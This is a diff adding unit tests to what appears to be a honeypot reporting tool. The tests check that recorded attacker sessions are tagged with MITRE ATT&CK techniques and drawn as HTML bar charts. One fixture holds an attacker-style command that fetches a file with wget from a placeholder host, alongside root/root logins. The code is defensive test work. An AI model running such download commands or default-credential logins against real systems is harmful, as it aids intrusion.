@@ -85,3 +85,22 @@ def test_nice_axis_maximum():
     from honeylab.html import _nice_max
 
     assert [_nice_max(v) for v in (0, 1, 3, 7, 12, 99, 101)] == [1, 1, 5, 10, 20, 100, 200]
+
+
+def test_technique_bars():
+    sessions = [
+        make_session(["uname -a"], logins=[("root", "root", True)]),
+        make_session(["uname -a; wget http://x/a"], logins=[("root", "root", True)]),
+    ]
+    sessions[1].id = "b" * 12
+    page = render(build_report(sessions))
+    assert (
+        '<a href="https://attack.mitre.org/techniques/T1105/">T1105</a> Ingress Tool Transfer'
+        in page
+    )
+    assert 'style="width:100.0%"' in page and 'style="width:50.0%"' in page
+    assert "T1078 Valid Accounts: 2 sessions (100%)" in page
+
+
+def test_no_techniques_message():
+    assert "No technique was seen." in render(build_report([make_session()]))
